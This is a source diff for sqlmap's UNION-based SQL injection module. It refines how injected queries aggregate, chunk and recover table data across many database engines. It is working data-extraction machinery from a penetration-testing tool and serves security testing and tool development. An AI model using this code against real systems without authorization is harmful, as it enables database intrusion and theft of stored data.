@@ -1,7 +1,7 @@
 #!/usr/bin/env python
 
 """
-Copyright (c) 2006-2026 sqlmap developers (https://sqlmap.org)
+Copyright (c) 2006-2027 sqlmap developers (https://sqlmap.org)
 See the file 'LICENSE' for copying permission
 """
 
@@ -17,6 +17,7 @@ from lib.core.common import calculateDeltaSeconds
 from lib.core.common import clearConsoleLine
 from lib.core.common import dataToStdout
 from lib.core.common import extractRegexResult
+from lib.core.common import filterNone
 from lib.core.common import firstNotNone
 from lib.core.common import flattenValue
 from lib.core.common import getConsoleWidth
@@ -27,14 +28,16 @@ from lib.core.common import incrementCounter
 from lib.core.common import initTechnique
 from lib.core.common import isDigit
 from lib.core.common import isListLike
-from lib.core.common import isNoneValue
 from lib.core.common import isNumPosStrValue
 from lib.core.common import listToStrValue
+from lib.core.common import maskNested
 from lib.core.common import parseUnionPage
-from lib.core.common import randomStr
+from lib.core.common import popValue
+from lib.core.common import pushValue
 from lib.core.common import removeReflectiveValues
 from lib.core.common import singleTimeDebugMessage
 from lib.core.common import singleTimeWarnMessage
+from lib.core.common import stripOrderBy
 from lib.core.common import unArrayizeValue
 from lib.core.common import wasLastResponseDBMSError
 from lib.core.common import zeroDepthSearch
@@ -48,13 +51,16 @@ from lib.core.data import logger
 from lib.core.data import queries
 from lib.core.dicts import FROM_DUMMY_TABLE
 from lib.core.enums import DBMS
+from lib.core.enums import FORK
 from lib.core.enums import HTTP_HEADER
 from lib.core.enums import PAYLOAD
 from lib.core.exception import SqlmapDataException
 from lib.core.exception import SqlmapSyntaxException
+from lib.core.settings import ACCESS_UNION_CHUNK_LENGTH
+from lib.core.settings import DUMP_SCALAR_REGEX
 from lib.core.settings import JSON_AGG_CHUNK_ROWS
 from lib.core.settings import MAX_BUFFERED_PARTIAL_UNION_LENGTH
-from lib.core.settings import NULL
+from lib.core.settings import MAX_FAILED_ROWS
 from lib.core.settings import SQL_SCALAR_REGEX
 from lib.core.settings import TURN_OFF_RESUME_INFO_LIMIT
 from lib.core.threads import getCurrentThreadData
@@ -66,8 +72,32 @@ from lib.utils.safe2bin import safecharencode
 from thirdparty import six
 from collections import OrderedDict
 
+def _parseJsonFloat(value):
+    """
+    Keeps the exact digits of a DECIMAL value (e.g. '12.50'), while an approximate number (e.g. '1.5000000e+000') is being normalized
+
+    >>> _parseJsonFloat('12345678901234567890.1200') == '12345678901234567890.1200'
+    True
+    >>> _parseJsonFloat('1.500000000000000e+000') == 1.5
+    True
+    """
+
+    return float(value) if 'e' in value.lower() else value
+
+def _jsonRow(delimiter, fields):
+    """
+    Returns the MySQL's JSON_ARRAYAGG() argument for given fields of a row
+    """
+
+    retVal = "CONCAT_WS('%s',%s)" % (delimiter, ','.join(fields))
+
+    # Note: TiDB returns the wrong rows (e.g. repeated last one) for (hex literals caused) binary values coming from the set operations
+    return "CONVERT(%s USING utf8mb4)" % retVal if Backend.isFork(FORK.TIDB) else retVal
+
 def _oneShotUnionUse(expression, unpack=True, limited=False):
     retVal = hashDBRetrieve("%s%s" % (conf.hexConvert or False, expression), checkConf=True)  # as UNION data is stored raw unconverted
+
+    trimmedRows = False
 
     threadData = getCurrentThreadData()
     threadData.resumed = retVal is not None
@@ -100,7 +130,7 @@ def _oneShotUnionUse(expression, unpack=True, limited=False):
         page, headers, _ = Request.queryPage(payload, content=True, raise404=False)
 
         if page and kb.chars.start.upper() in page and kb.chars.start not in page:
-            singleTimeWarnMessage("results seems to be upper-cased by force. sqlmap will automatically lower-case them")
+            singleTimeWarnMessage("results seem to be forcibly upper-cased. sqlmap will automatically lower-case them")
 
             page = page.lower()
 
@@ -114,8 +144,10 @@ def _oneShotUnionUse(expression, unpack=True, limited=False):
                     if output:
                         try:
                             retVal = None
-                            output_decoded = htmlUnescape(output)
-                            json_data = json.loads(output_decoded, object_pairs_hook=OrderedDict)
+                            try:
+                                json_data = json.loads(output, object_pairs_hook=OrderedDict, parse_float=_parseJsonFloat)
+                            except ValueError:  # Note: (HTML) page is regularly already decoded at this point
+                                json_data = json.loads(htmlUnescape(output), object_pairs_hook=OrderedDict, parse_float=_parseJsonFloat)
 
                             if not isinstance(json_data, list):
                                 json_data = [json_data]
@@ -126,8 +158,8 @@ def _oneShotUnionUse(expression, unpack=True, limited=False):
                                 if fields:
                                     parts = []
                                     for row in json_data:
-                                        # is-None (not falsy) check: a real 0 / '' / False are values, only JSON null is NULL
-                                        parts.append("%s%s%s" % (kb.chars.start, kb.chars.delimiter.join(NULL if row.get(field) is None else getUnicode(row.get(field)) for field in fields), kb.chars.stop))
+                                        # is-None (not falsy) check: a real 0 / '' / False are values, only JSON null is NULL (Note: ' ' as with all other queries - cf. DUMP_REPLACEMENTS)
+                                        parts.append("%s%s%s" % (kb.chars.start, kb.chars.delimiter.join(" " if row.get(field) is None else getUnicode(int(row.get(field)) if isinstance(row.get(field), bool) else row.get(field)) for field in fields), kb.chars.stop))
                                     retVal = "".join(parts)
                         except:
                             retVal = None
@@ -136,13 +168,21 @@ def _oneShotUnionUse(expression, unpack=True, limited=False):
                 elif Backend.getIdentifiedDbms() in (DBMS.PGSQL, DBMS.H2, DBMS.HSQLDB, DBMS.FIREBIRD):
                     output = extractRegexResult(r"(?P<result>%s.*%s)" % (kb.chars.start, kb.chars.stop), removeReflectiveValues(_page, payload), re.DOTALL)
                     if output:
-                        retVal = output
+                        # each entry carries its own markers, so an aggregate cut short (e.g. by a target truncating long values) still parses - just without its
+                        # tail; it gives itself away by a (partial) leading marker right after the last complete entry
+                        # ponytail: a cut exactly between two entries stays undetected (no trailing marker for the aggregate as a whole)
+                        _ = removeReflectiveValues(_page, payload)
+                        if _[_.rfind(kb.chars.stop) + len(kb.chars.stop):][:1] == kb.chars.start[:1]:
+                            kb.respTruncated = True
+                        else:
+                            retVal = output
                 else:
                     output = extractRegexResult(r"%s(?P<result>.*?)%s" % (kb.chars.start, kb.chars.stop), removeReflectiveValues(_page, payload))
                     if output:
                         try:
                             retVal = ""
-                            for row in json.loads(output):
+                            for row in json.loads(output, parse_float=_parseJsonFloat):
+                                row = ' ' if row is None else getUnicode(row)
                                 # NOTE: for cases with automatic MySQL Base64 encoding of JSON array values, like: ["base64:type15:MQ=="]
                                 for match in re.finditer(r"base64:type\d+:([^ ]+)", row):
                                     row = row.replace(match.group(0), decodeBase64(match.group(1), binary=False))
@@ -172,12 +212,36 @@ def _oneShotUnionUse(expression, unpack=True, limited=False):
                 )
 
             # Automatically patching last char trimming cases
-            if kb.chars.stop not in (page or "") and kb.chars.stop[:-1] in (page or ""):
+            # Note: value itself can look like it right after the leading marker (e.g. 'qpxkq' + 'xxx...' in case of 'qxxxq')
+            trimmedStop = r"(?<!%s)%s" % (kb.chars.start[:-1], kb.chars.stop[:-1])
+            if kb.chars.stop not in (page or "") and re.search(trimmedStop, page or ""):
                 warnMsg = "automatically patching output having last char trimmed"
                 singleTimeWarnMessage(warnMsg)
-                page = page.replace(kb.chars.stop[:-1], kb.chars.stop)
+                page = re.sub(trimmedStop, kb.chars.stop, page)
 
             retVal = _("(?P<result>%s.*%s)" % (kb.chars.start, kb.chars.stop))
+
+            # Note: textual results of expressions are being trimmed to 255 characters on Microsoft Access
+            if Backend.isDbms(DBMS.ACCESS) and (page or "").count(kb.chars.start) > (page or "").count(kb.chars.stop):
+                fields = agent.getFields(expression)[6]
+
+                if not (limited or re.search(r"(?i)\ASELECT\s+TOP\s+1\s", expression)):
+                    kb.respTruncated = trimmedRows = True   # Note: entries are going to be retrieved one by one (cf. unionUse())
+                elif not fields.startswith("MID("):
+                    parts = []
+
+                    while not parts or parts[-1]:
+                        part = _oneShotUnionUse(agent.replaceField(expression, fields, queries[DBMS.ACCESS].substring.query % (agent.nullCastConcatFields(fields), len(parts) * ACCESS_UNION_CHUNK_LENGTH + 1, ACCESS_UNION_CHUNK_LENGTH)), unpack, limited)
+                        parts.append(extractRegexResult(r"(?s)%s(?P<result>.*?)%s" % (kb.chars.start, kb.chars.stop), part))
+
+                    retVal = "%s%s%s" % (kb.chars.start, "".join(filterNone(parts)), kb.chars.stop) if parts[-1] is not None else None
+
+            # Note: entries without the trailing marker are being skipped by parseUnionPage()
+            elif retVal and (page or "").count(kb.chars.start) > (page or "").count(kb.chars.stop):
+                warnMsg = "some of the entries are (most probably) going to be missing, because "
+                warnMsg += "the server trimmed them. You are advised to try to "
+                warnMsg += "retrieve fewer columns at once (e.g. with option '-C')"
+                singleTimeWarnMessage(warnMsg)
 
         if retVal is not None:
             retVal = getUnicode(retVal, kb.pageEncoding)
@@ -186,7 +250,10 @@ def _oneShotUnionUse(expression, unpack=True, limited=False):
             if Backend.isDbms(DBMS.MSSQL) and wasLastResponseDBMSError():
                 retVal = htmlUnescape(retVal).replace("<br>", "\n")
 
-            hashDBWrite("%s%s" % (conf.hexConvert or False, expression), retVal)
+            if not trimmedRows:
+                hashDBWrite("%s%s" % (conf.hexConvert or False, expression), retVal)
+
+            Request.checkInband(payload)
 
         elif not kb.jsonAggMode:
             trimmed = _("%s(?P<result>.*?)<" % (kb.chars.start))
@@ -197,11 +264,11 @@ def _oneShotUnionUse(expression, unpack=True, limited=False):
                 warnMsg += safecharencode(trimmed)
                 logger.warning(warnMsg)
 
-            elif re.search(r"ORDER BY [^ ]+\Z", expression):
+            elif re.search(r"ORDER BY (?:\"[^\"]+\"|`[^`]+`|[^ \"`])+\Z", expression):
                 debugMsg = "retrying failed SQL query without the ORDER BY clause"
                 singleTimeDebugMessage(debugMsg)
 
-                expression = re.sub(r"\s*ORDER BY [^ ]+\Z", "", expression)
+                expression = re.sub(r"\s*ORDER BY (?:\"[^\"]+\"|`[^`]+`|[^ \"`])+\Z", "", expression)
                 retVal = _oneShotUnionUse(expression, unpack, limited)
 
             elif kb.nchar and re.search(r" AS N(CHAR|VARCHAR)", agent.nullAndCastField(expression)):
@@ -210,11 +277,26 @@ def _oneShotUnionUse(expression, unpack=True, limited=False):
 
                 kb.nchar = False
                 retVal = _oneShotUnionUse(expression, unpack, limited)
+
+                if retVal is None:  # Note: not the culprit (e.g. empty table), while otherwise all non-ASCII characters would be lost from here on
+                    kb.nchar = True
+
+            if retVal is None and not Request.checkInband():
+                retVal = _oneShotUnionUse(expression, unpack, limited)
     else:
         vector = kb.injection.data[PAYLOAD.TECHNIQUE.UNION].vector
         kb.unionDuplicates = vector[7]
 
     return retVal
+
+def _resumeInfo(value):
+    """
+    Informs that the (whole) output comes from the session file (i.e. could be outdated)
+    """
+
+    if value and getCurrentThreadData().resumed and not kb.bruteMode:
+        count = len(arrayizeValue(value))
+        logger.info("resumed %d entr%s from the stored session" % (count, 'y' if count == 1 else "ies"))
 
 def configUnion(char=None, columns=None):
     def _configUnionChar(char):
@@ -237,17 +319,33 @@ def configUnion(char=None, columns=None):
             colsStart, colsStop = columns, columns
 
         if not isDigit(colsStart) or not isDigit(colsStop):
-            raise SqlmapSyntaxException("--union-cols must be a range of integers")
+            raise SqlmapSyntaxException("option '--union-cols' must be a range of integers")
 
         conf.uColsStart, conf.uColsStop = int(colsStart), int(colsStop)
 
+        if conf.uColsStart < 1:
+            raise SqlmapSyntaxException("option '--union-cols' must have values greater than zero (>0)")
+
         if conf.uColsStart > conf.uColsStop:
-            errMsg = "--union-cols range has to represent lower to "
+            errMsg = "option '--union-cols' range has to represent lower to "
             errMsg += "higher number of columns"
             raise SqlmapSyntaxException(errMsg)
 
     _configUnionChar(char)
     _configUnionCols(conf.uCols or columns)
+
+def _nullField(field):
+    """
+    Returns (casted) field where NULL is replaced, also in case of '--no-cast', as otherwise CONCAT_WS() skips such
+    value (i.e. shifting the following ones), while GROUP_CONCAT() and LIST() skip the whole row
+    """
+
+    if conf.noCast and Backend.isDbms(DBMS.MYSQL):
+        return queries[DBMS.MYSQL].isnull.query % field
+    elif conf.noCast and Backend.getIdentifiedDbms() in (DBMS.H2, DBMS.HSQLDB, DBMS.FIREBIRD):
+        return "COALESCE(%s||'',' ')" % field
+    else:
+        return agent.nullAndCastField(field)
 
 def _chunkedJsonAggUse(expression, expressionFields, expressionFieldsList, count):
     """
@@ -271,18 +369,44 @@ def _chunkedJsonAggUse(expression, expressionFields, expressionFieldsList, count
     # a stable total ordering (all output columns) so the LIMIT/OFFSET windows never overlap or drop rows
     base = re.sub(r"(?i)\s+ORDER BY\s+.+\Z", "", expression)
     orderBy = "ORDER BY %s" % ','.join(str(_ + 1) for _ in range(len(expressionFieldsList)))
-    nulled = [agent.nullAndCastField(_) for _ in expressionFieldsList]
+
+    # The outer aggregate is a separate SELECT scope: a qualified field (users.name) or an expression
+    # (LENGTH(name)) from the original query cannot be re-evaluated there, and a derived table exposes
+    # bare output column names. Alias every projected field inside the derived table and aggregate the
+    # aliases outside. Plain (bare/quoted) column names are visible as-is and need no rewrite; a top-level
+    # DISTINCT or a wildcard is left to the per-row fallback (safer than rewriting them).
+    identifier = r'(?:\w+|`[^`]+`|"[^"]+"|\[[^\]]+\])'
+    if all(re.match(r"\A%s\Z" % identifier, _.strip()) for _ in expressionFieldsList):
+        aliasedBase, aliases = base, expressionFieldsList
+    else:
+        if re.match(r"(?i)\s*SELECT\s+DISTINCT\b", base) or expressionFields not in base:
+            return None
+        innerFields, aliases = [], []
+        for index, field in enumerate(expressionFieldsList):
+            field = field.strip()
+            if not field or field.startswith("*"):
+                return None
+            match = re.match(r"(?is)\A(.+?)\s+AS\s+(%s)\Z" % identifier, field)
+            if match and match.group(1).count('(') == match.group(1).count(')'):     # e.g. not 'CAST(a AS CHAR)'
+                innerFields.append(field)
+                aliases.append(match.group(2))
+            else:
+                alias = "sqlmap_c%d" % index
+                innerFields.append("%s AS %s" % (field, alias))
+                aliases.append(alias)
+        aliasedBase = agent.replaceField(base, expressionFields, ", ".join(innerFields))
+    nulled = [_nullField(_) for _ in aliases]
 
     # per-DBMS: aggregate-over-windowed-columns expression (mirrors the single-shot branches) plus
     # the "K rows at offset" window clause appended to the inner derived table
     if dbms == DBMS.MYSQL:
-        aggExpr = "CONCAT('%s',JSON_ARRAYAGG(CONCAT_WS('%s',%s)),'%s')" % (start, delimiter, ','.join(nulled), stop)
+        aggExpr = "CONCAT('%s',JSON_ARRAYAGG(%s),'%s')" % (start, _jsonRow(delimiter, nulled), stop)
         window = lambda o, k: "%s LIMIT %d,%d" % (orderBy, o, k)
     elif dbms == DBMS.PGSQL:
-        aggExpr = "STRING_AGG('%s'||%s||'%s','')" % (start, ("||'%s'||" % delimiter).join("COALESCE(%s::text,' ')" % _ for _ in expressionFieldsList), stop)
+        aggExpr = "STRING_AGG('%s'||%s||'%s','')" % (start, ("||'%s'||" % delimiter).join("COALESCE(%s::text,' ')" % _ for _ in aliases), stop)
         window = lambda o, k: "%s LIMIT %d OFFSET %d" % (orderBy, k, o)
     elif dbms == DBMS.SQLITE:
-        aggExpr = "'%s'||JSON_GROUP_ARRAY(%s)||'%s'" % (start, ("||'%s'||" % delimiter).join("COALESCE(%s,' ')" % _ for _ in expressionFieldsList), stop)
+        aggExpr = "'%s'||JSON_GROUP_ARRAY(%s)||'%s'" % (start, ("||'%s'||" % delimiter).join("COALESCE(%s,' ')" % _ for _ in aliases), stop)
         window = lambda o, k: "%s LIMIT %d OFFSET %d" % (orderBy, k, o)
     elif dbms in (DBMS.H2, DBMS.HSQLDB):
         aggExpr = "GROUP_CONCAT('%s'||%s||'%s' SEPARATOR '')" % (start, ("||'%s'||" % delimiter).join(nulled), stop)
@@ -291,7 +415,7 @@ def _chunkedJsonAggUse(expression, expressionFields, expressionFieldsList, count
         aggExpr = "LIST('%s'||%s||'%s','')" % (start, ("||'%s'||" % delimiter).join(nulled), stop)
         window = lambda o, k: "%s ROWS %d TO %d" % (orderBy, o + 1, o + k)
 
-    debugMsg = "single-shot UNION dump output was too large; switching to "
+    debugMsg = "single-shot UNION dump output was too large, switching to "
     debugMsg += "chunked (windowed) JSON aggregation of %d entries" % count
     singleTimeDebugMessage(debugMsg)
 
@@ -300,9 +424,10 @@ def _chunkedJsonAggUse(expression, expressionFields, expressionFieldsList, count
     offset = 0
 
     while offset < count:
-        query = "SELECT %s FROM (%s %s) %s" % (aggExpr, base, window(offset, chunk), randomStr())
+        query = "SELECT %s FROM (%s %s) %s" % (aggExpr, aliasedBase, window(offset, chunk), kb.aliasName)     # Note: not a random one, as query is the key for resuming of its output
 
         kb.jsonAggMode = True
+        kb.respTruncated = False    # Note: not being reset in case of a resumed output
         output = _oneShotUnionUse(query, False)
         kb.jsonAggMode = False
 
@@ -344,51 +469,57 @@ def unionUse(expression, unpack=True, dump=False):
     # Set kb.partRun in case the engine is called from the API or a JSON report is being collected
     kb.partRun = getPartRun(alias=False) if (conf.api or conf.reportJson) else None
 
-    if expressionFieldsList and len(expressionFieldsList) > 1 and "ORDER BY" in expression.upper():
+    # Note: (outer) LIMIT/OFFSET/FETCH would apply to the single aggregated row (i.e. being ignored), while Microsoft SQL Server's FOR JSON wraps the whole statement
+    limited = not Backend.isDbms(DBMS.MSSQL) and any(zeroDepthSearch(expression.upper(), _) for _ in (" LIMIT ", " OFFSET ", " FETCH ")) or Backend.isDbms(DBMS.SYBASE) and re.search(r"(?i)\ASELECT TOP \d+ .+ ORDER BY ", expression) is not None
+
+    if not limited and expressionFieldsList and len(expressionFieldsList) > 1 and "ORDER BY" in expression.upper() and not (Backend.isDbms(DBMS.ACCESS) and re.search(r"(?i)\ASELECT\s+TOP\s", expression)):  # Note: in combination with the (outer) LIMIT, ordering decides which rows are being returned
         # Only remove outer ordering. Nested ORDER BY clauses can select which
         # rows survive a ROWNUM/TOP limit and must remain intact.
-        positions = set(index for keyword in set(re.findall(r"(?i)ORDER BY", expression)) for index in zeroDepthSearch(expression, keyword))
-        expression = re.sub(r"(?i)ORDER BY\s+[\w.]+(?:\s+(?:ASC|DESC)\b)?(?:\s*,\s*[\w.]+(?:\s+(?:ASC|DESC)\b)?)*", lambda match: "" if match.start() in positions else match.group(0), expression)
+        match = re.search(r"(?is)\bORDER BY\s.+?(?=\s+(?:LIMIT|OFFSET|FETCH|ROWS|FOR)\b|\Z)", maskNested(expression))
+        if match:
+            expression = expression[:match.start()] + expression[match.end():]
         debugMsg = "stripping ORDER BY clause from statement because "
         debugMsg += "it does not play well with UNION query SQL injection"
         singleTimeDebugMessage(debugMsg)
 
-    # Note: (outer) LIMIT/OFFSET/FETCH would apply to the single aggregated row (i.e. being ignored), while Microsoft SQL Server's FOR JSON wraps the whole statement
-    limited = not Backend.isDbms(DBMS.MSSQL) and any(zeroDepthSearch(expression.upper(), _) for _ in (" LIMIT ", " OFFSET ", " FETCH "))
-
     # Note: Oracle, PostgreSQL, Microsoft SQL Server and SQLite aggregate the raw (not hex-converted) fields, while parseUnionPage() decodes them all in case of '--hex'
     if not limited and Backend.getIdentifiedDbms() in (DBMS.MYSQL, DBMS.ORACLE, DBMS.PGSQL, DBMS.MSSQL, DBMS.SQLITE, DBMS.H2, DBMS.HSQLDB, DBMS.FIREBIRD) and expressionFields and not any((conf.binaryFields, conf.limitStart, conf.limitStop, conf.disableJson)) and not (conf.hexConvert and Backend.getIdentifiedDbms() in (DBMS.ORACLE, DBMS.PGSQL, DBMS.MSSQL, DBMS.SQLITE)):
         match = re.search(r"SELECT\s*(.+?)\bFROM", expression, re.I)
-        if match and not (Backend.isDbms(DBMS.ORACLE) and FROM_DUMMY_TABLE[DBMS.ORACLE] in expression) and not re.search(r"\b(MIN|MAX|COUNT|EXISTS)\(", expression):
+        if match and not (Backend.isDbms(DBMS.ORACLE) and FROM_DUMMY_TABLE[DBMS.ORACLE] in expression) and not re.search(r"\b(MIN|MAX|COUNT|EXISTS)\(", maskNested(expression)):
             kb.jsonAggMode = True
             if Backend.isDbms(DBMS.MYSQL):
-                query = expression.replace(expressionFields, "CONCAT('%s',JSON_ARRAYAGG(CONCAT_WS('%s',%s)),'%s')" % (kb.chars.start, kb.chars.delimiter, ','.join(agent.nullAndCastField(field) for field in expressionFieldsList), kb.chars.stop), 1)
+                query = agent.replaceField(expression, expressionFields, "CONCAT('%s',JSON_ARRAYAGG(%s),'%s')" % (kb.chars.start, _jsonRow(kb.chars.delimiter, [_nullField(field) for field in expressionFieldsList]), kb.chars.stop))
             elif Backend.isDbms(DBMS.ORACLE):
-                query = expression.replace(expressionFields, "'%s'||JSON_ARRAYAGG(%s)||'%s'" % (kb.chars.start, ("||'%s'||" % kb.chars.delimiter).join(expressionFieldsList), kb.chars.stop), 1)
+                query = agent.replaceField(expression, expressionFields, "'%s'||JSON_ARRAYAGG(%s%s NULL ON NULL)||'%s'" % (kb.chars.start, ("||'%s'||" % kb.chars.delimiter).join(("NVL(%s||'',' ')" % field if len(expressionFieldsList) > 1 else field) for field in expressionFieldsList), " ORDER BY ROWNUM" if " ORDER BY " in expression.upper() else "", kb.chars.stop))
             elif Backend.isDbms(DBMS.SQLITE):
-                query = expression.replace(expressionFields, "'%s'||JSON_GROUP_ARRAY(%s)||'%s'" % (kb.chars.start, ("||'%s'||" % kb.chars.delimiter).join("COALESCE(%s,' ')" % field for field in expressionFieldsList), kb.chars.stop), 1)
+                query = agent.replaceField(expression, expressionFields, "'%s'||JSON_GROUP_ARRAY(%s)||'%s'" % (kb.chars.start, ("||'%s'||" % kb.chars.delimiter).join("COALESCE(%s,' ')" % field for field in expressionFieldsList), kb.chars.stop))
             elif Backend.isDbms(DBMS.PGSQL):
-                query = expression.replace(expressionFields, "STRING_AGG('%s'||%s||'%s','')" % (kb.chars.start, ("||'%s'||" % kb.chars.delimiter).join("COALESCE(%s::text,' ')" % field for field in expressionFieldsList), kb.chars.stop), 1)
+                query = agent.replaceField(expression, expressionFields, "STRING_AGG('%s'||%s||'%s','')" % (kb.chars.start, ("||'%s'||" % kb.chars.delimiter).join("COALESCE(%s::text,' ')" % field for field in expressionFieldsList), kb.chars.stop))
             elif Backend.isDbms(DBMS.MSSQL):
-                query = "'%s'+(%s FOR JSON AUTO, INCLUDE_NULL_VALUES)+'%s'" % (kb.chars.start, expression, kb.chars.stop)
+                # Note: FOR JSON returns floating point numbers in their full precision
+                fields = [re.sub(r"\ACONVERT\(NVARCHAR\(50\),(.+?),\(CASE WHEN .+\Z", r"\g<1>", _) for _ in expressionFieldsList]
+
+                # Note: FOR JSON refuses unnamed columns (e.g. schemas.name+'.'+sysobjects.name)
+                aliased = ','.join("%s AS sqlmap_c%d" % (field, index) if re.search(r"[^\w\s.*\[\]\"]", field) and not re.search(r"(?i)\sAS\s+\w+\Z", field) else field for index, field in enumerate(fields))
+                query = "'%s'+(%s FOR JSON AUTO, INCLUDE_NULL_VALUES)+'%s'" % (kb.chars.start, agent.replaceField(expression, expressionFields, aliased), kb.chars.stop)
             elif Backend.getIdentifiedDbms() in (DBMS.H2, DBMS.HSQLDB):
-                query = expression.replace(expressionFields, "GROUP_CONCAT('%s'||%s||'%s' SEPARATOR '')" % (kb.chars.start, ("||'%s'||" % kb.chars.delimiter).join(agent.nullAndCastField(field) for field in expressionFieldsList), kb.chars.stop), 1)
+                query = agent.replaceField(expression, expressionFields, "GROUP_CONCAT('%s'||%s||'%s' SEPARATOR '')" % (kb.chars.start, ("||'%s'||" % kb.chars.delimiter).join(_nullField(field) for field in expressionFieldsList), kb.chars.stop))
             elif Backend.isDbms(DBMS.FIREBIRD):
-                query = expression.replace(expressionFields, "LIST('%s'||%s||'%s','')" % (kb.chars.start, ("||'%s'||" % kb.chars.delimiter).join(agent.nullAndCastField(field) for field in expressionFieldsList), kb.chars.stop), 1)
+                query = agent.replaceField(expression, expressionFields, "LIST('%s'||%s||'%s','')" % (kb.chars.start, ("||'%s'||" % kb.chars.delimiter).join(_nullField(field) for field in expressionFieldsList), kb.chars.stop))
             output = _oneShotUnionUse(query, False)
             value = parseUnionPage(output)
+            _resumeInfo(value)
             kb.jsonAggMode = False
+            truncated = kb.respTruncated    # Note: being reset by the following request(s)
 
             # If the single-shot aggregate failed (typically too large for the DBMS packet limit /
             # response cap) and the table is large, retrieve the rows in bounded windows (chunked
             # JSON aggregation) before the slow per-row fallback. Done here (independent of the
             # detected UNION where-clause) so it engages for any dumpable FROM-table query.
-            if value is None and " FROM " in expression.upper() and not re.search(SQL_SCALAR_REGEX, expression, re.I) and not any((conf.disableJson, conf.binaryFields, conf.limitStart, conf.limitStop)):
-                chunkCountExpr = expression.replace(expressionFields, queries[Backend.getIdentifiedDbms()].count.query % '*', 1)
-                if " ORDER BY " in chunkCountExpr.upper():
-                    chunkCountExpr = chunkCountExpr[:chunkCountExpr.upper().rindex(" ORDER BY ")]
+            if value is None and " FROM " in expression.upper() and not re.search(DUMP_SCALAR_REGEX if dump else SQL_SCALAR_REGEX, expression, re.I) and not any((conf.disableJson, conf.binaryFields, conf.limitStart, conf.limitStop)):
+                chunkCountExpr = stripOrderBy(agent.replaceField(expression, expressionFields, queries[Backend.getIdentifiedDbms()].count.query % '*'))
                 chunkCount = unArrayizeValue(parseUnionPage(_oneShotUnionUse(chunkCountExpr, unpack)))
-                if isNumPosStrValue(chunkCount) and (int(chunkCount) >= JSON_AGG_CHUNK_ROWS or kb.respTruncated):
+                if isNumPosStrValue(chunkCount) and (int(chunkCount) >= JSON_AGG_CHUNK_ROWS or truncated):
                     value = _chunkedJsonAggUse(expression, expressionFields, expressionFieldsList, int(chunkCount))
 
     # We have to check if the SQL query might return multiple entries
@@ -396,18 +527,14 @@ def unionUse(expression, unpack=True, dump=False):
     # SQL limiting the query output one entry at a time
     # NOTE: we assume that only queries that get data from a table can
     # return multiple entries
-    if value is None and (kb.injection.data[PAYLOAD.TECHNIQUE.UNION].where == PAYLOAD.WHERE.NEGATIVE or kb.forcePartialUnion or conf.forcePartial or (dump and (conf.limitStart or conf.limitStop)) or "LIMIT " in expression.upper()) and " FROM " in expression.upper() and ((Backend.getIdentifiedDbms() not in FROM_DUMMY_TABLE) or (Backend.getIdentifiedDbms() in FROM_DUMMY_TABLE and not expression.upper().endswith(FROM_DUMMY_TABLE[Backend.getIdentifiedDbms()]))) and not re.search(SQL_SCALAR_REGEX, expression, re.I):
+    if value is None and (kb.injection.data[PAYLOAD.TECHNIQUE.UNION].where == PAYLOAD.WHERE.NEGATIVE or kb.forcePartialUnion or conf.forcePartial or (dump and (conf.limitStart or conf.limitStop)) or "LIMIT " in expression.upper() or limited and Backend.isDbms(DBMS.SYBASE)) and " FROM " in expression.upper() and ((Backend.getIdentifiedDbms() not in FROM_DUMMY_TABLE) or (Backend.getIdentifiedDbms() in FROM_DUMMY_TABLE and not expression.upper().endswith(FROM_DUMMY_TABLE[Backend.getIdentifiedDbms()]))) and not re.search(DUMP_SCALAR_REGEX if dump else SQL_SCALAR_REGEX, expression, re.I):
         expression, limitCond, topLimit, startLimit, stopLimit = agent.limitCondition(expression, dump)
 
         if limitCond:
             # Count the number of SQL query entries output. NOTE: always COUNT(*) (row count); a single
             # field must NOT use COUNT(field) as that excludes NULLs and would drop NULL-valued rows from
             # the dump (e.g. a column whose value is NULL on some rows).
-            countedExpression = expression.replace(expressionFields, queries[Backend.getIdentifiedDbms()].count.query % '*', 1)
-
-            if " ORDER BY " in countedExpression.upper():
-                _ = countedExpression.upper().rindex(" ORDER BY ")
-                countedExpression = countedExpression[:_]
+            countedExpression = stripOrderBy(agent.replaceField(expression, expressionFields, queries[Backend.getIdentifiedDbms()].count.query % '*'))
 
             output = _oneShotUnionUse(countedExpression, unpack)
             count = unArrayizeValue(parseUnionPage(output))
@@ -439,6 +566,9 @@ def unionUse(expression, unpack=True, dump=False):
                 else:
                     value = []  # for empty tables
                 return value
+
+            if startLimit and startLimit >= stopLimit:  # Note: nothing left past the offset
+                return []
 
             if isNumPosStrValue(count) and int(count) > 1:
                 threadData = getCurrentThreadData()
@@ -486,6 +616,9 @@ def unionUse(expression, unpack=True, dump=False):
                                 field = None
 
                             limitedExpr = agent.limitQuery(num, expression, field)
+
+                            if Backend.isDbms(DBMS.MAXDB):  # Note: LIMIT is allowed only at the end of a whole statement (i.e. not usable in other techniques)
+                                limitedExpr += " %s" % (queries[DBMS.MAXDB].limit.query % (num, 1))
                             output = _oneShotUnionUse(limitedExpr, unpack, True)
 
                             if not kb.threadContinue:
@@ -529,7 +662,7 @@ def unionUse(expression, unpack=True, dump=False):
 
                                     while threadData.shared.buffered and (threadData.shared.lastFlushed + 1 >= threadData.shared.buffered[0][0] or len(threadData.shared.buffered) > MAX_BUFFERED_PARTIAL_UNION_LENGTH):
                                         threadData.shared.lastFlushed, _ = threadData.shared.buffered[0]
-                                        if not isNoneValue(_):
+                                        if _ not in (None, [[]]):  # Note: row consisting of empty value(s) is a legitimate one
                                             threadData.shared.value.extend(arrayizeValue(_))
                                         del threadData.shared.buffered[0]
 
@@ -541,6 +674,14 @@ def unionUse(expression, unpack=True, dump=False):
                                         status = "%s..." % status[:width - 3]
 
                                     dataToStdout("%s\n" % status)
+
+                            else:
+                                warnMsg = "some of the entries are going to be missing, because they "
+                                warnMsg += "could not be retrieved%s" % (" (e.g. because of switch '--no-cast' and NULL values)" if conf.noCast else ". You are advised to retrieve fewer columns at once (option '-C')" if dump else "")
+                                singleTimeWarnMessage(warnMsg)
+
+                                if not kb.dumpTable and threadData.shared.counter >= MAX_FAILED_ROWS and not threadData.shared.buffered and not threadData.shared.value:
+                                    break
 
                     runThreads(numThreads, unionThread)
 
@@ -555,15 +696,32 @@ def unionUse(expression, unpack=True, dump=False):
                     logger.warning(warnMsg)
 
                 finally:
-                    for _ in sorted(threadData.shared.buffered):
-                        if not isNoneValue(_[1]):
+                    for _ in (() if abortedFlag and conf.api and kb.dumpTable else sorted(threadData.shared.buffered)):  # Note: next page of rows continues after the last retrieved one, hence there must be no gaps
+                        if _[1] not in (None, [[]]):
                             threadData.shared.value.extend(arrayizeValue(_[1]))
